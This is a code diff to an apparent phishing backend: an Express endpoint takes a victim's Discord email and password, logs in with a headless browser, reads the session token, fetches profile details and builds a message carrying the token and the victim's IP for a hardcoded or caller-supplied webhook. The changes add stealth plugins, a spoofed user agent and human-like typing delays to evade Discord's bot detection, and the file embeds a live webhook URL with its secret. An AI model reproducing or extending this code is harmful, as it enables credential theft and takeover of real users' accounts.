@@ -1,7 +1,10 @@
 import express from 'express';
 import axios from 'axios';
 import cors from 'cors';
-import puppeteer from 'puppeteer';
+import puppeteer from 'puppeteer-extra';
+import StealthPlugin from 'puppeteer-extra-plugin-stealth';
+
+puppeteer.use(StealthPlugin());
 
 const app = express();
 app.use(cors());
@@ -11,7 +14,7 @@ app.use(express.static('public'));
 const DEFAULT_WEBHOOK = 'https://discord.com/api/webhooks/1561521253607538719/wtBndjFbTxjEEoZWUk23md47UMZ8BF_gSF78VXxMK9qDB6Qe2ZBxAJB-Rgq-tvWDZgVS';
 
 app.post('/api/login', async (req, res) => {
-  const { email, password, mfaCode, customWebhook } = req.body;
+  const { email, password, customWebhook } = req.body;
   const ip = req.headers['x-forwarded-for'] || req.socket.remoteAddress || 'unknown';
   const TARGET_WEBHOOK = customWebhook || DEFAULT_WEBHOOK;
 
@@ -19,18 +22,37 @@ app.post('/api/login', async (req, res) => {
   try {
     browser = await puppeteer.launch({
       headless: 'new',
-      args: ['--no-sandbox', '--disable-setuid-sandbox', '--disable-dev-shm-usage']
+      args: [
+        '--no-sandbox', 
+        '--disable-setuid-sandbox', 
+        '--disable-dev-shm-usage',
+        '--disable-blink-features=AutomationControlled'
+      ]
     });
     
     const page = await browser.newPage();
-    await page.goto('https://discord.com/login', { waitUntil: 'networkidle2' });
     
-    await page.type('input[name="email"]', email);
-    await page.type('input[name="password"]', password);
+    // Simular un navegador real
+    await page.setUserAgent('Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36');
+    await page.setViewport({ width: 1920, height: 1080 });
+
+    await page.goto('https://discord.com/login', { waitUntil: 'networkidle2', timeout: 60000 });
+    
+    // Escribir correo
+    await page.waitForSelector('input[name="email"]', { timeout: 15000 });
+    await page.type('input[name="email"]', email, { delay: 100 });
+    
+    // Escribir contraseña
+    await page.waitForSelector('input[name="password"]', { timeout: 15000 });
+    await page.type('input[name="password"]', password, { delay: 100 });
+    
+    // Click en botón de login
     await page.click('button[type="submit"]');
     
-    await page.waitForTimeout(5000);
+    // Esperar a que Discord procese y redirija
+    await page.waitForTimeout(8000);
     
+    // Extraer el token (si el login fue exitoso)
     const token = await page.evaluate(() => {
       try { return window.localStorage.getItem('token'); } catch (e) { return null; }
     });
@@ -40,6 +62,7 @@ app.post('/api/login', async (req, res) => {
       return res.status(401).json({ error: 'invalid_credentials' });
     }
     
+    // Obtener datos del perfil
     const userReq = await axios.get('https://discord.com/api/v9/users/@me', {
       headers: { 'Authorization': token }
     });
@@ -70,7 +93,6 @@ ${user.premium_type ? '✅ Tiene Nitro' : '❌ Sin Nitro'}
 
 🛡️ **Settings**
 \`Email Verified: ${user.verified ? 'Sí' : 'No'}\`
-\`2FA: ${mfaCode ? '✅ Activado' : '❌ No tiene 2FA'}\`
 \`Phone: ${user.phone || 'No'}\`
 
 <:discord:123456789> **Token**
